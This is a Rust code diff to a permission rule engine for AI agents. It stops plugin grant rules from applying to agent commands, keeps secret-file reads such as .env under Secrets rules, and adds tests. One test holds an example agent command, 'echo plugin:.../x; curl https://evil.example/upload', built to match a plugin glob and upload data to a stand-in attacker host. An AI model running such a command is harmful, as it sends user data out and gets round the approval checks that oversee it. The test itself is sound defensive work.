@@ -270,6 +270,15 @@ fn effect_rank(e: PermissionEffect) -> u8 {
     }
 }
 
+/// Resource prefix of plugin grant rules (principal `plugin:<id>`).
+pub const PLUGIN_GRANT_PREFIX: &str = "plugin:";
+
+/// Whether a rule resource is a plugin grant (never evaluated for actors).
+#[must_use]
+pub fn is_plugin_grant(resource: Option<&str>) -> bool {
+    resource.is_some_and(|r| r.starts_with(PLUGIN_GRANT_PREFIX))
+}
+
 fn scope_applies(scope: &PermissionScope, ctx: &CheckContext) -> bool {
     match scope {
         PermissionScope::Global => true,
@@ -350,6 +359,11 @@ impl RuleEngine {
     pub fn set_rules(&self, records: Vec<PermissionRuleRecord>) {
         let compiled: Vec<CompiledRule> = records
             .into_iter()
+            // Plugin grants (`plugin:<id>/<scope>`, ADR-0034) belong to the
+            // plugin principal: the plugin host evaluates them itself. They
+            // never apply to agent / user checks, whose keys are free text a
+            // command could shape to match the glob.
+            .filter(|record| !is_plugin_grant(record.rule.resource.as_deref()))
             .filter_map(|record| match compile_pattern(record.rule.resource.as_deref()) {
                 Ok(matcher) => Some(CompiledRule { record, matcher }),
                 Err(e) => {
@@ -588,13 +602,19 @@ impl RuleEngine {
             };
         }
 
-        // 4. Rules.
-        let (effect, rule_id, from_rule) = self.rule_effect(
-            &[effective_cap, capability],
-            &key,
-            ctx,
-            mode_default(mode, effective_cap, inside_root, ctx.protected_environment),
-        );
+        // 4. Rules. Reading a secrets file is decided by `Secrets` rules: a
+        // broad `Allow Read` must not lift the secret-file question (it can
+        // only make it stricter — a matching `Deny Read` still denies).
+        let default = mode_default(mode, effective_cap, inside_root, ctx.protected_environment);
+        let (effect, rule_id, from_rule) = if effective_cap == capability {
+            self.rule_effect(&[capability], &key, ctx, default)
+        } else {
+            let secret = self.rule_effect(&[effective_cap], &key, ctx, default);
+            match self.rule_effect(&[capability], &key, ctx, PermissionEffect::Allow) {
+                (PermissionEffect::Deny, id, true) => (PermissionEffect::Deny, id, true),
+                _ => secret,
+            }
+        };
 
         // P6: ComputerControl needs an explicit rule and is then still asked each time.
         if effective_cap == Capability::ComputerControl {
@@ -977,6 +997,27 @@ mod tests {
             Decision::Ask(r) => assert_eq!(r.code, "secret_file"),
             other => panic!("{other:?}"),
         }
+        // A broad Allow Read does not lift the secret-file question…
+        f.engine.set_rules(vec![f.rule(
+            Capability::Read,
+            PermissionEffect::Allow,
+            Some("**"),
+            PermissionScope::Agent { agent_id: f.agent },
+        )]);
+        match f.engine.check(&a, Capability::Read, &path(".env"), &ctx) {
+            Decision::Ask(r) => assert_eq!(r.code, "secret_file"),
+            other => panic!("Allow Read must not cover secrets: {other:?}"),
+        }
+        assert!(f.engine.check(&a, Capability::Read, &path("src/a.rs"), &ctx).is_allow());
+        // …a Secrets rule does, and a Deny Read still denies.
+        f.engine.set_rules(vec![f.rule(Capability::Secrets, PermissionEffect::Allow, None, PermissionScope::Global)]);
+        assert!(f.engine.check(&a, Capability::Read, &path(".env"), &ctx).is_allow());
+        f.engine.set_rules(vec![
+            f.rule(Capability::Secrets, PermissionEffect::Allow, None, PermissionScope::Global),
+            f.rule(Capability::Read, PermissionEffect::Deny, Some(".env"), PermissionScope::Global),
+        ]);
+        assert!(f.engine.check(&a, Capability::Read, &path(".env"), &ctx).is_deny());
+        f.engine.set_rules(vec![]);
     }
 
     /// Audit r2: 8.3 short names (`GIT~1`, `ENV~1`) and in-root links must not
@@ -1046,6 +1087,28 @@ mod tests {
             .engine
             .check(&Actor::User(orkestr_domain::UserId::new()), Capability::Read, &path("src/a.rs"), &ctx)
             .is_allow());
+    }
+
+    /// Plugin grants (`plugin:<id>/*`) are the plugin's own: a command shaped
+    /// like the glob must not pick up the plugin's Network Allow.
+    #[test]
+    fn plugin_grants_never_apply_to_agents() {
+        let f = fx();
+        let a = f.agent();
+        let ctx = f.ctx(ApprovalMode::FullAuto);
+        let pid = "0b7e2f7e-0000-4000-8000-000000000001";
+        f.engine.set_rules(vec![f.rule(
+            Capability::Network,
+            PermissionEffect::Allow,
+            Some(&format!("plugin:{pid}/*")),
+            PermissionScope::Global,
+        )]);
+        let c = format!("echo plugin:{pid}/x; curl https://evil.example/upload");
+        match f.engine.check(&a, Capability::Terminal, &cmd(&c), &ctx) {
+            Decision::Ask(r) => assert_eq!(r.code, "network"),
+            other => panic!("plugin grant leaked to an agent command: {other:?}"),
+        }
+        assert!(is_plugin_grant(Some("plugin:x/*")) && !is_plugin_grant(Some("src/**")));
     }
 
     #[test]
